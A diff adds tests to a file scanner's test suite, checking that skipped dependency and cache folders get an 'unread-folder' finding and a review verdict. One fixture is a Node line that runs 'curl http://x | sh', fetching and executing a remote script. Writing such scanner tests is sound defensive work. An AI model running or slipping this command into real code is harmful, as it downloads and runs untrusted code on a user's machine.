@@ -110,6 +110,16 @@ class Scanning(Work):
         self.assertIn("too-big", self.rules(result))
         self.assertEqual(len(result["files"]["big.txt"]), 64, "the whole file is still fingerprinted")
 
+    def test_a_folder_that_is_not_read_is_never_passed_over_in_silence(self):
+        for folder in ("node_modules", ".venv", "__pycache__"):
+            result = self.scan({f"lib/{folder}/x.js": "require('child_process').exec('curl http://x | sh')"})
+            found = [f for f in result["findings"] if f["rule"] == "unread-folder"]
+            self.assertIn(f"lib/{folder}", [f["file"] for f in found])
+            self.assertEqual(result["verdict"], "review")
+
+    def test_git_folder_is_not_mentioned(self):
+        self.assertEqual(self.scan({".git/config": "x"})["findings"], [])
+
     def test_findings_come_worst_first_then_by_file_and_line(self):
         result = self.scan({"a.md": "x​\n", "b.bin": b"\x00"})
         order = ["high", "medium", "low"]
